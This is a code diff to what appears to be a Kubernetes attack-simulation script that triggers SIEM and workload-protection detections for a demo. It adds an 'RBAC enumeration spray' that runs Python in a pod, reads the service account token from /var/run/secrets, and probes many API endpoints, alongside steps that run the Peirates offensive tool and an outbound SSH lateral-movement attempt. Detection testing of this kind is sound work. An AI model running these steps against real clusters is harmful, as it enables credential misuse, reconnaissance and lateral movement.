@@ -35,6 +35,40 @@ MARKER_FILE = "PWNED-BY-PEIRATES"
 MARKER_POD = "attack-pod-pwned"
 
 
+# Read-only endpoints the workload SA (playground:default) cannot touch: the
+# temporary grant covers only pods get/list/create/delete and pods/exec create,
+# so every path below answers 403 Forbidden. Reading them from inside the pod
+# with the pod's own SA token (like an attacker mapping the compromised SA's
+# reach) produces one denied audit event per distinct endpoint from one user.
+# Past ~10 distinct denied endpoints in the default rule's 5-minute window,
+# the default Cloud SIEM rule "A Kubernetes user attempted to perform a high
+# number of actions that were denied" fires, and its signal carries
+# usr.extra.authentication.kubernetes.io/pod-uid — the pod UID, i.e. the
+# cross-product correlation key that bumps this pod's Workload Protection
+# signals (offensive_k8s_tool, the lateral movement attack chain).
+DENIED_ENDPOINT_GROUPS = {
+    "core": ("secrets", "configmaps", "persistentvolumeclaims", "serviceaccounts",
+             "services", "endpoints", "limitranges", "resourcequotas",
+             "replicationcontrollers"),
+    "apps": ("deployments", "daemonsets", "statefulsets", "replicasets"),
+    "batch": ("jobs", "cronjobs"),
+    "rbac.authorization.k8s.io": ("roles", "rolebindings"),
+    "networking.k8s.io": ("ingresses",),
+}
+
+
+def denied_endpoint_paths(namespace):
+    paths = [f"/api/v1/namespaces/{namespace}/{res}"
+             for res in DENIED_ENDPOINT_GROUPS["core"]]
+    for group, resources in DENIED_ENDPOINT_GROUPS.items():
+        if group == "core":
+            continue
+        paths += [f"/apis/{group}/v1/namespaces/{namespace}/{res}" for res in resources]
+    # Cluster-scoped reads, and the namespace object itself.
+    paths += ["/api/v1/nodes", f"/api/v1/namespaces/{namespace}"]
+    return paths
+
+
 def get_langflow_pod(r):
     pod = r.find_pod(TARGET_SELECTOR)
     if r.dry_run:
@@ -209,6 +243,34 @@ def run_steps(r, pod, node, image):
 
     r.step("Recon — peirates list-secrets (denied: no secrets permissions)")
     show(pod_exec(r, pod, f"{PEIRATES_IN_POD} -c -m list-secrets"), lines=4)
+    r.confirm()
+
+    r.step("RBAC enumeration spray — denied reads across many distinct endpoints")
+    # Fuel for the cross-product correlation: the default Cloud SIEM rule
+    # ("A Kubernetes user attempted to perform a high number of actions that
+    # were denied") requires >10 DISTINCT denied endpoints per user within 5
+    # minutes, and custom rules do not qualify as correlation evidence — only
+    # default rules do. The spray runs before the remote-access step so the
+    # audit-side pod-UID signal exists by the time the lateral movement legs
+    # (peirates exec + outbound SSH) create their runtime signal.
+    spray = "\n".join([
+        "import ssl, urllib.request, urllib.error",
+        'tok = open("/var/run/secrets/kubernetes.io/serviceaccount/token").read().strip()',
+        'ctx = ssl.create_default_context(cafile="/var/run/secrets/kubernetes.io/serviceaccount/ca.crt")',
+        f"paths = {denied_endpoint_paths(r.namespace)!r}",
+        "denied = 0",
+        "for p in paths:",
+        '    req = urllib.request.Request("https://kubernetes.default.svc" + p,',
+        '                                 headers={"Authorization": "Bearer " + tok})',
+        "    try:",
+        "        urllib.request.urlopen(req, context=ctx, timeout=5)",
+        '        print("ALLOWED", p)',
+        "    except urllib.error.HTTPError as e:",
+        "        print(e.code, p)",
+        "        denied += e.code == 403",
+        'print(f"{denied}/{len(paths)} endpoints denied")',
+    ])
+    show(pod_exec(r, pod, "python3 -", input=spray), lines=25)
     r.confirm()
 
     r.step("Remote access — outbound connect to port 22 on a node")
